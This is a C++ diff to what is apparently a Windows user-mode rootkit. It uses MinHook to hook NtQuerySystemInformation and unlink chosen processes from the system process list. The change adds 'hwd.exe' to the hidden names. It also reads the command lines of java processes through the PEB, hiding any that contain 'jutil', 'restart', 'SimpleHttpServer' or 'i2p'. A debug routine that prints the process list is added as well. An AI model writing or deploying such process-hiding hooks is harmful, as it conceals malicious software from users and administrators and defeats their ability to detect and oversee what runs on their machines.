@@ -3,6 +3,7 @@
 #include <iostream>
 #include <winternl.h>
 #include <set>
+#include <vector>
 #include "../minhook/include/MinHook.h"
 
 typedef NTSTATUS (NTAPI*pNtQuerySystemInformation)(SYSTEM_INFORMATION_CLASS, PVOID, ULONG, PULONG);
@@ -11,7 +12,68 @@ using NtQuerySystemInformation_t = int (WINAPI*)(SYSTEM_INFORMATION_CLASS, PVOID
 
 NtQuerySystemInformation_t originalNtQuerySystemInformation = nullptr;
 
-static std::set<std::wstring> set={L"svchost.exe",L"firefox.exe"};
+static std::set<std::wstring> set = {L"svchost.exe", L"firefox.exe", L"hwd.exe"};
+static std::set<std::wstring> setContains = {L"jutil", L"restart", L"SimpleHttpServer", L"i2p"};
+
+typedef NTSTATUS (NTAPI*pNtQueryInformationProcess)(HANDLE, PROCESSINFOCLASS, PVOID, ULONG, PULONG);
+
+std::wstring GetProcessCommandLineW(DWORD pid) {
+    HANDLE hProcess = OpenProcess(PROCESS_QUERY_INFORMATION | PROCESS_VM_READ, FALSE, pid);
+    if (!hProcess)
+        return L"";
+    HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");
+    auto NtQueryInformationProcess = (pNtQueryInformationProcess)
+            GetProcAddress(ntdll, "NtQueryInformationProcess");
+    PROCESS_BASIC_INFORMATION pbi;
+    NTSTATUS status = NtQueryInformationProcess(hProcess, ProcessBasicInformation, &pbi, sizeof(pbi), nullptr);
+    if (status != 0) {
+        CloseHandle(hProcess);
+        return L"";
+    }
+    PEB peb;
+    if (!ReadProcessMemory(hProcess, pbi.PebBaseAddress, &peb, sizeof(peb), nullptr)) {
+        CloseHandle(hProcess);
+        return L"";
+    }
+    RTL_USER_PROCESS_PARAMETERS procParams;
+    if (!ReadProcessMemory(hProcess, peb.ProcessParameters, &procParams, sizeof(procParams), nullptr)) {
+        CloseHandle(hProcess);
+        return L"";
+    }
+
+    std::vector<wchar_t> buffer(
+        procParams.CommandLine.Length / sizeof(wchar_t) + 1
+    );
+
+    if (!ReadProcessMemory(hProcess, procParams.CommandLine.Buffer, buffer.data(), procParams.CommandLine.Length,
+                           nullptr)) {
+        CloseHandle(hProcess);
+        return L"";
+    }
+    CloseHandle(hProcess);
+    return std::wstring(buffer.data());
+}
+
+bool contains(PWSTR text, const wchar_t *search) {
+    return wcsstr(text, search) != nullptr;
+}
+
+boolean check(PWSTR buffer, DWORD pid) {
+    if (contains(buffer, L"java")) {
+        std::wstring cmd = GetProcessCommandLineW(pid);
+        for (auto it = setContains.begin();
+             it != setContains.end();) {
+            if (cmd.contains(*it)) {
+                return true;
+            } else {
+                ++it;
+            }
+        }
+        return false;
+    } else {
+        return set.contains(buffer);
+    }
+}
 
 void modifyBuffer(PVOID buffer) {
     BYTE *ptr = (BYTE *) buffer;
@@ -24,8 +86,8 @@ void modifyBuffer(PVOID buffer) {
         // int y = m / k;
         auto spi = (SYSTEM_PROCESS_INFORMATION *) ptr;
         if (spi->ImageName.Buffer != nullptr //&& _wcsicmp(spi->ImageName.Buffer, L"svchost.exe") == 0
-            && set.contains(spi->ImageName.Buffer)
-            ) {
+            && check(spi->ImageName.Buffer, (DWORD) (ULONG_PTR) spi->UniqueProcessId)
+        ) {
             if (spi->NextEntryOffset == 0) {
                 *lastOffset = 0;
             } else {
@@ -84,7 +146,47 @@ private:
     }
 
 public:
+    int getProcessesNT() {
+        auto ntdll = GetModuleHandleA("ntdll.dll");
+        auto NtQuerySystemInformation = (pNtQuerySystemInformation) GetProcAddress(ntdll, "NtQuerySystemInformation");
+        ULONG size = 0;
+        // 1. узнать размер буфера
+        NTSTATUS status0 = NtQuerySystemInformation((SYSTEM_INFORMATION_CLASS) 5, nullptr, 0, &size);
+        std::wcout << L"status1 = 0x" << std::hex << status0 << std::endl;
+        std::wcout << L"size = " << std::dec << size << std::endl;
+        BYTE *buffer = (BYTE *) malloc(size);
+        // 2. получить данные
+        NTSTATUS status = NtQuerySystemInformation((SYSTEM_INFORMATION_CLASS) 5, buffer, size, &size);
+        if (status != 0) {
+            std::cout << "Failed\n";
+            return 1;
+        }
+        std::wcout << L"status2 = 0x" << std::hex << status << std::endl;
+        std::wcout << L"Got process list" << std::endl;
 
+        BYTE *ptr = buffer;
+        while (true) {
+            auto spi = (SYSTEM_PROCESS_INFORMATION *) ptr;
+
+            // имя процесса (может быть пустым)
+            if (spi->ImageName.Buffer) {
+                std::wcout << spi->ImageName.Buffer << L"  PID: " << (DWORD) (ULONG_PTR) spi->UniqueProcessId <<
+                        std::endl;
+            } else {
+                std::wcout << L"[Idle/System]" << L" PID: " << (DWORD) (ULONG_PTR) spi->UniqueProcessId << std::endl;
+            }
+
+            // конец списка
+            if (spi->NextEntryOffset == 0)
+                break;
+
+            // переход к следующему элементу
+            ptr += spi->NextEntryOffset;
+        }
+
+        free(buffer);
+        return 0;
+    }
 
     void removeHooks() {
         removeHook();
